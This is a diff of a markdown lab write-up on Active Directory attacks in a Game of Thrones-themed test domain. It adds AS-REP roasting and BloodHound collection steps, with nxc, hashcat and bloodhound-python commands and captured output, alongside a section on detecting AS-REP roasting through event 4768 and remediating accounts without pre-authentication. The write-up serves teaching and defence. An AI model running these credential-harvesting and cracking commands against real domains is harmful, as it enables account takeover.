@@ -155,6 +155,7 @@ Version: dev (n/a) - 12/08/26 - Ronnie Flathers @ropnop
 ## 3. Valid Username - Looking for Passwords
 
 **Brute Forcing**
+
 With a valid username list, an attacker can attempt to password spray. It is ideal to get the password policy before this, but valid credentials are needed. Here is an example attempt at using the valid username list, and attempting to find a simple password of someone's first name.
 
 ```bash
@@ -225,6 +226,22 @@ SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.loca
 SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\jaime.lannister:jaime.lannister STATUS_LOGON_FAILURE
 ...
 ```
+
+**ASREPRoast**
+
+With a list of valid users, we can also see if any users are AS-REP-roastable. AS-REP roasting targets domain accounts that have Kerberos pre-authentication disabled, letting an attacker request a response encrypted with that account's password key from the domain controller and crack it offline, with no valid credentials required. We are able to use this technique to get a hash for brandon.stark and subsequently crack it with hashcat mode 18200.
+
+```bash
+nxc ldap 192.168.56.11 -u north.sevenkingdoms.users.txt  -p '' --asreproast north.asreproast.hash 
+LDAP        192.168.56.11   389    WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:None) (channel binding:No TLS cert) 
+[-] Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)
+[-] Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)
+LDAP        192.168.56.11   389    WINTERFELL       $krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL:<HASH>
+
+hashcat -m 18200 --force -a 0 north.asreproast.hash /usr/share/wordlists/rockyou.txt --show
+$krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL:<HASH>:<PASSWORD>
+```
+ 
 ## 4. Credentialed Enumeration
 
 Finding cleartext passwords, nt hashes, or kerberos tickets for valid users in a domain opens up the door to credentialed enumeration. With a valid user that we can connect with, we are able to gain much more information about the domain.
@@ -274,6 +291,20 @@ SMB         192.168.56.11   445    WINTERFELL       NETLOGON        READ        
 SMB         192.168.56.11   445    WINTERFELL       SYSVOL          READ            Logon server share
 ...
 ```
+**Run Bloodhound**
+
+Bloodhound is a fantastic tool for enumerating an AD domain. It gives us information on domains, computers, users, groups, GPOs, and also what permissions domain users have over others. It provides a graphical interface that attackers can use to map out the attack chain.
+
+We can collect the bloodhound data, zip it, and start the web service with the following commands:
+```bash
+bloodhound-python -u 'hodor@north.sevenkingdoms.local' -p 'hodor' -ns 192.168.56.11 -d north.sevenkingdoms.local -dc winterfell.north.sevenkingdoms.local -c all
+
+zip -r north.sevenkingdoms.local_bh.zip *.json
+
+bloodhound-start
+```
+
+
 **Check Kerberoastable Users**
 
 We can run Impacket's GetUserSPNs.py tool to check for Kerberoastable users. We can save the hashes to an output file for later cracking, or a pass-the-hash attack. We see that on the north.sevenkingdoms.local domain, we get hashes for sansa.stark, jon.snow, and sql_svc.
@@ -423,7 +454,51 @@ Get-ADUserResultantPasswordPolicy -Identity hodor
 
 Current NIST guidance (SP 800-63B) favors length and checking against known-bad passwords over forced periodic rotation and complexity rules.
 
-## 4. Kerberoasting
+## 4. AS-REP Roasting
+
+### Summary
+
+Normally, a user must prove they know their password (pre-authentication) before the domain controller hands out any material encrypted with it. When an account has the "Do not require Kerberos preauthentication" flag set, the DC skips that check and returns the encrypted data to anyone who asks. Unlike Kerberoasting, the attacker doesn't need a domain account, only a list of usernames, such as one pulled from null session enumeration earlier in this series. The result is cracked offline, so there are no failed logons or lockouts. The flag is usually set for legacy compatibility and then forgotten, which is why a single misconfigured account can expose a domain.
+
+### Detection
+
+| | |
+|---|---|
+| Windows event | **4768**, a Kerberos authentication ticket (TGT) was requested |
+| Audit policy | *Advanced Audit Policy > Account Logon > Audit Kerberos Authentication Service* (Success), on the DCs |
+| MITRE ATT&CK | T1558.004, Steal or Forge Kerberos Tickets: AS-REP Roasting (Credential Access) |
+
+The fields that make a 4768 stand out:
+
+- **Pre-Authentication Type `0`** means the ticket was issued with no pre-authentication. A normal logon shows type `2` (encrypted timestamp). Type `0` only occurs for accounts with the flag set, so this check produces very few false positives, and any hit is also a finding about a misconfigured account.
+- **Ticket Encryption Type `0x17`** (RC4) is the weaker, faster-to-crack choice that attack tools prefer.
+- **Result code `0x0`**, since the request succeeds.
+- **Source and volume.** One address requesting tickets for many different usernames in a short window, which is how a tool tests a list.
+
+### Remediation and Prevention
+
+**1. Find the exposed accounts.**
+
+```powershell
+Get-ADUser -Filter 'DoesNotRequirePreAuth -eq $true' `
+  -Properties DoesNotRequirePreAuth, PasswordLastSet, MemberOf |
+  Select-Object SamAccountName, PasswordLastSet, MemberOf
+```
+
+**2. Turn pre-authentication back on.** This is the real fix, and it makes the attack impossible against that account:
+
+```powershell
+Set-ADAccountControl -Identity <account> -DoesNotRequirePreAuth $false
+```
+
+You can also clear *Do not require Kerberos preauthentication* in the account's properties under the Account tab.
+
+**3. If the flag has to stay,** because a legacy application needs it, compensate:
+- Set a long random password (25 characters or more) so a captured response can't be cracked in practice.
+- Enforce AES with `Set-ADUser <account> -KerberosEncryptionType AES128,AES256`, then reset the password so AES keys exist.
+- Keep the account unprivileged and document why the exception exists.
+
+## 5. Kerberoasting
 
 ### Summary
 
@@ -477,7 +552,8 @@ The domain-wide equivalent is the GPO *Network security: Configure encryption ty
 - Remove SPNs that are no longer needed (`setspn -D`).
 - Never give SPNs to privileged accounts such as Domain Admins. A cracked service account should not equal domain compromise.
 - Apply least privilege to every service account.
-- 
+
+
 <!--end-->
 
 ## References
